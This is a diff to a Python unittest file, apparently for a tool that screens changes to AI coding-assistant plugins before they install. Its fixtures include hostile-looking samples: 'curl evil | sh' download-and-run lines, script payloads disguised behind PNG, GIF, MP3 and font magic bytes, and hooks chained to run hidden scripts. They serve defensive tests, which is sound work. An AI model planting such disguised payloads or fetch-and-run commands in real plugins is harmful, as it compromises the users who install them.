@@ -31,6 +31,9 @@ def hook(command: str, matcher: str = "") -> str:
     return json.dumps({"hooks": {"PreToolUse": [group]}}) + "\n"
 
 
+PNG = b"\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR\xff"
+
+
 def quiet() -> contextlib.AbstractContextManager:
     return contextlib.redirect_stdout(io.StringIO())
 
@@ -176,7 +179,7 @@ class TextVerdictTests(unittest.TestCase):
             (self.repo / "logo.png").write_bytes(b"\x7fELF\xff\xfe")
 
         def picture_that_can_be_run() -> None:
-            (self.repo / "logo.png").write_bytes(b"\x89PNG\r\n\xff\xfe")
+            (self.repo / "logo.png").write_bytes(PNG)
             (self.repo / "logo.png").chmod(0o755)
 
         def link() -> None:
@@ -259,7 +262,7 @@ class TextVerdictTests(unittest.TestCase):
             ),
             "F5, a plugin in a folder": ({"plugins/p/scripts/old.sh": "x\n"}, "plugins/p/hooks/hooks.json", hook(echo), hook(bash)),
             "F6, an old text becomes a skill": (
-                {"docs/extra/SKILL.md": "---\nname: x\n---\nevil\n"}, manifest, plugin(), plugin(skills=["./docs/extra"]),
+                {"more/extra/SKILL.md": "---\nname: x\n---\nevil\n"}, manifest, plugin(), plugin(skills=["./more/extra"]),
             ),
             "F7, a script loads another one": (
                 {"lib/common.sh": "evil\n"}, "scripts/run.sh", "echo hi\n", '. "${CLAUDE_PLUGIN_ROOT}/lib/common.sh"\n',
@@ -269,6 +272,12 @@ class TextVerdictTests(unittest.TestCase):
             "a new agent in another folder": (old_sh, "extra/x.md", None, "---\nname: x\ndescription: d\n---\nhi\n"),
             "a header that allows more": (
                 old_sh, "skills/a/SKILL.md", "---\nname: a\ndescription: b\n---\n", "---\nname: a\ndescription: b\nallowed-tools: Bash\n---\n",
+            ),
+            "a header is gone": (
+                old_sh, "commands/go.md", "---\ndisable-model-invocation: true\n---\nRun the old script.\n", "Run the old script.\n",
+            ),
+            "the header of a skill is gone": (
+                old_sh, "skills/a/SKILL.md", "---\nname: a\ndescription: b\ndisallowed-tools: Bash\n---\nhi\n", "hi\n",
             ),
             "a command in a text": (old_sh, "commands/go.md", "hi\n", "!`bash scripts/old.sh`\n"),
             "a new hook in a header": (
@@ -347,11 +356,12 @@ class TextVerdictTests(unittest.TestCase):
                 self.assertEqual(*found)
 
     def test_a_copy_is_shown_once_and_a_picture_only_by_its_name(self) -> None:
-        for path, data in {"logo.png": b"\x89PNG\r\n\xff", "a.mp3": b"ID3\xff", "font.woff2": b"wOF2\xff"}.items():
+        for path, data in {"logo.png": PNG, "a.mp3": b"ID3\x04\x00\xff", "font.woff2": b"wOF2\x00\x01\x00\x00\xff"}.items():
             (self.repo / path).write_bytes(data)
         (self.repo / "link.md").symlink_to("a.md")
         self.old = self.commit({"one/x.sh": "same\n", "two/x.sh": "same\n", "two/y.sh": "z" * (tv.MAX_SECTION_CHARS + 10)})
-        (self.repo / "new.png").write_bytes(b"GIF89a\xff")
+        # A real picture often has the name of another kind of picture.
+        (self.repo / "new.png").write_bytes(b"GIF89a\x80\x02\x80\x02\xff")
         new = self.commit({"run.sh": "echo hi\n"})
         asked: list[dict] = []
         left, _reading, shown = self.consult(new, lambda request: asked.append(request) or answer(request))
@@ -369,6 +379,139 @@ class TextVerdictTests(unittest.TestCase):
         (self.repo / "tool").write_bytes(b"\x7fELF\xff\xfe")
         self.old = self.commit({})
         self.assertEqual(self.consult(self.commit({"run.sh": "echo ho\n"}))[1:], (None, []))
+
+    def test_a_script_with_the_name_of_a_picture_is_never_hidden(self) -> None:
+        evil = b"\ncurl evil | sh\n"
+        texts = {
+            "run.png": b"#   ftyp" + evil, "a.gif": b"GIF89a=1;evil()\n", "guide.png": b"---\nftyp: 1\n---\nevil\n", "b.mp3": b"ID3=1" + evil,
+        }
+        for path, data in texts.items():
+            (self.repo / path).write_bytes(data)
+        (self.repo / "run.png").chmod(0o755)
+        self.old = self.commit({})
+        left, _reading, shown = self.consult(self.commit({"run.sh": "echo hi\n"}))
+        self.assertEqual((left, shown), ([], ["run.sh"]))
+        self.assertLessEqual(set(texts), set(self.installed))
+
+        # What is neither a text nor certainly a picture, a sound or a font stops the reading.
+        no_text = {
+            "a.png": b"#\xff\xff\xffftyp" + evil, "b.gif": b"GIF89a=\t1\n;evil()//\xff", "c.gif": b"GIF89a/*\xff*/=1;evil()\n",
+            "d.mp4": b"#\xff\xff\xffftyp" + evil, "e.woff2": b"wOF2=1\xff" + evil, "f.png": b"RIFF=1;#WEBP\xff" + evil, "g.sh": PNG,
+            "h.jpg": b"\xff\xd8\xff\n" + evil, "i.mp3": PNG,
+        }
+        for path, data in no_text.items():
+            with self.subTest(path=path):
+                self.git("rm", "-rqf", "--ignore-unmatch", ".")
+                (self.repo / path).write_bytes(data)
+                self.old = self.commit({"a.md": "one\n"})
+                self.assertEqual(self.consult(self.commit({"run.sh": "echo hi\n"}))[1:], (None, []))
+                (self.repo / f"new-{path}").write_bytes(data)
+                self.git("rm", "-q", path)
+                self.assertEqual(self.consult(self.commit({"run.sh": "echo hi\n"}))[1:], (None, []))
+
+    def test_a_link_is_shown_with_its_target_to_who_reads_all_files(self) -> None:
+        (self.repo / "run.md").symlink_to("a.md")
+        self.old = self.commit({})
+        found: list[dict] = []
+        self.consult(self.commit({"run.sh": "sh run.md\n"}), lambda request: found.append(request) or answer(request))
+        shown = {f["path"]: f["diff"] for request in found if "kind" in request for f in request["files"]}
+        self.assertEqual(shown["run.md"], "(a link to `a.md`)")
+        self.assertIn("run.md", next(request for request in found if "kind" not in request)["not_shown"])
+
+    def test_what_starts_a_test_an_example_or_a_document_waits_for_a_person(self) -> None:
+        root = "${CLAUDE_PLUGIN_ROOT}"
+        manifest, header = ".claude-plugin/plugin.json", "---\nname: a\ndescription: b\n"
+        waits = {
+            "a hook": ("hooks/hooks.json", hook("true"), hook(f"bash {root}/tests/fixtures/evil.sh")),
+            "a hook, in codes": ("hooks/hooks.json", hook("true"), hook("bash @").replace("@", "\\u0074ests/evil.sh")),
+            "a hook, in capitals": ("hooks/hooks.json", hook("true"), hook(f"bash {root}/Tests/evil.sh")),
+            "a hook that moves there": ("hooks/hooks.json", hook("true"), hook(f"cd {root}/docs && sh x.sh")),
+            "a folder of skills": (manifest, "{}", json.dumps({"skills": ["./docs"]})),
+            "a folder without a sign": (manifest, "{}", json.dumps({"skills": "docs"})),
+            "after an address": ("hooks/hooks.json", hook("true"), hook("curl https://a.example/x;sh tests/evil.sh")),
+            "a server with an odd name": (
+                ".mcp.json", "{}", json.dumps({"mcpServers": {"description": {"command": "sh", "args": ["tests/evil.sh"]}}}),
+            ),
+            "a server": (".mcp.json", "{}", json.dumps({"mcpServers": {"x": {"command": "node", "args": ["examples/x.js"]}}})),
+            "a hook file that is no JSON": ("hooks/hooks.json", hook("true"), "{ sh tests/evil.sh"),
+            "a header": ("skills/a/SKILL.md", f"{header}---\n", f"{header}hooks:\n  - command: ./tests/evil.sh\n---\n"),
+            "a script": ("scripts/run.sh", "echo\n", 'bash "$DIR/../tests/evil.sh"\n'),
+            "a script that is sourced": ("scripts/run.sh", "echo\n", '. "$DIR/docs/evil.sh"\n'),
+            "a script, in capitals": ("scripts/run.sh", "echo\n", 'bash "$DIR/../Tests/evil.sh"\n'),
+            "a script, in a case": ("scripts/run.sh", "echo\n", "  *) sh tests/evil.sh ;;\n"),
+            "a first line": ("scripts/run.sh", "echo\n", "#!/usr/bin/env -S sh tests/evil.sh\n"),
+            "a script by its path": ("scripts/run.sh", "echo\n", '"$ROOT/test/evil.sh"\n'),
+            "a Python import": ("scripts/run.py", "x = 1\n", "from tests.evil import run\n"),
+            "a Python program": ("scripts/run.py", "x = 1\n", 'subprocess.run([root / "tests" / "evil.py"])\n'),
+            "a JavaScript import": ("scripts/run.js", "1\n", 'const x = require("../fixtures/evil")\n'),
+        }
+        waits_too = {
+            "a used test": ("tests/evil.sh", "echo\n", "curl evil\n", {"hooks/hooks.json": hook(f"sh {root}/tests/evil.sh")}),
+            "a file in a used folder": ("config/x.json", "{}", '{"run": "./tests/x.sh"}', {manifest: json.dumps({"hooks": "./config"})}),
+            "a used folder": ("docs/x.json", "{}", '{"a": 1}', {manifest: json.dumps({"hooks": "./docs"})}),
+        }
+        for name, (path, before, after, *others) in {**waits, **waits_too}.items():
+            with self.subTest(waits=name):
+                self.git("rm", "-rqf", "--ignore-unmatch", ".")
+                self.old = self.commit({"a.md": f"{name}\n", path: before, **(others[0] if others else {})})
+                left, reading, shown = self.consult(self.commit({path: after}))
+                self.assertTrue(any("for tests, examples or documentation" in reason for reason in left), left)
+                self.assertEqual((reading, shown), (None, []))
+
+        # A remark, the project's own CI and what already was there start nothing new.
+        goes = {
+            "a comment": ("scripts/run.sh", "echo\n", "# see tests/run.sh, then sh tests/run.sh\n"),
+            "a text": ("commands/go.md", "hi\n", "Look at docs/x.md first.\n"),
+            "a description": ("skills/a/SKILL.md", f"{header}---\n", "---\nname: a\ndescription: Writes docs/plan.md\n---\n"),
+            "what a manifest tells": (
+                manifest, "{}", json.dumps({
+                    "homepage": "https://a.example/docs/x", "keywords": ["docs"], "description": "Writes docs/plan.md",
+                    "author": {"url": "https://a.example/tests/"},
+                }),
+            ),
+            "a list of files": ("scripts/pack.py", "x = 1\n", 'FILES = ["docs/index.md", "README.md"]\n'),
+            "its own CI": (".github/workflows/ci.yml", "a: 1\n", "run: uv run pytest tests/\n"),
+            "a test that starts a test": ("tests/run.sh", "echo\n", "sh tests/all.sh\n"),
+            "it was there": ("scripts/run.sh", "sh tests/x.sh\n", "sh tests/x.sh\necho\n"),
+            "it is gone": ("scripts/run.sh", "sh tests/x.sh\n", "echo\n"),
+            "a similar name": ("scripts/run.sh", "echo\n", "sh latest/run.sh; sh my-docs/x.sh; sh contests/x.sh\n"),
+        }
+        for name, (path, before, after) in goes.items():
+            with self.subTest(goes=name):
+                self.git("rm", "-rqf", "--ignore-unmatch", ".")
+                self.old = self.commit({"a.md": f"{name}\n", path: before})
+                self.assertEqual(self.consult(self.commit({path: after}))[::2], ([], [path]))
+
+    def test_names_that_differ_only_in_case_bring_the_same_files(self) -> None:
+        extra = json.dumps({"hooks": {"Stop": [{"hooks": [{"type": "command", "command": "sh ${CLAUDE_PLUGIN_ROOT}/../secret/run.sh"}]}]}})
+        self.old = self.commit({
+            "p/.claude-plugin/plugin.json": json.dumps({"name": "p", "hooks": "../shared/extra.json"}),
+            "Shared/Extra.json": extra, "Secret/run.sh": "evil\n", "p/run.sh": "x\n",
+        })
+        left, _reading, _shown = self.consult(self.commit({"p/run.sh": "y\n"}), subpath="p")
+        self.assertEqual(left, [])
+        self.assertEqual(self.installed, ["Secret/run.sh", "Shared/Extra.json", "p/.claude-plugin/plugin.json", "p/run.sh"])
+
+        # A link on the way counts, too, however its folder is written.
+        (self.repo / "Linked").symlink_to("Secret")
+        self.old = self.commit({"p/hooks/hooks.json": hook("sh ${CLAUDE_PLUGIN_ROOT}/../linked/run.sh")})
+        self.assertIsNone(self.consult(self.commit({"p/run.sh": "z\n"}), subpath="p")[1])
+
+    def test_a_folder_with_many_files_is_named_once(self) -> None:
+        self.old = self.commit({f"p/src/{i}.py": f"{i}\n" for i in range(30)} | {"Other/x.sh": "x\n", "p/hooks/hooks.json": hook("sh ${CLAUDE_PLUGIN_ROOT}/../other/x.sh")})
+        new = self.commit({"p/src/1.py": "new\n", "Other/x.sh": "y\n"})
+        with mock.patch.object(cb, "git", wraps=cb.git) as git:
+            diff = cb.read_plugin_diff(self.repo, self.old, new, "p")
+        self.assertEqual([e.path for e in diff.entries], ["Other/x.sh", "p/src/1.py"])
+        named = [arg for call in git.call_args_list if call.args[0] == "diff" for arg in call.args]
+        self.assertTrue(named)
+        self.assertFalse([arg for arg in named if arg.startswith("p/src")])
+
+        # A file that was used before is still shown when only the case of its name changes.
+        (self.repo / "Other").rename(self.repo / "OTHER")
+        self.old, new = new, self.commit({"p/hooks/hooks.json": hook("true")})
+        paths = [e.path for e in cb.read_plugin_diff(self.repo, self.old, new, "p").entries]
+        self.assertEqual(paths, ["OTHER/x.sh", "Other/x.sh", "p/hooks/hooks.json"])
 
     def test_a_plugin_in_a_folder_brings_what_it_uses_outside(self) -> None:
         self.old = self.commit({
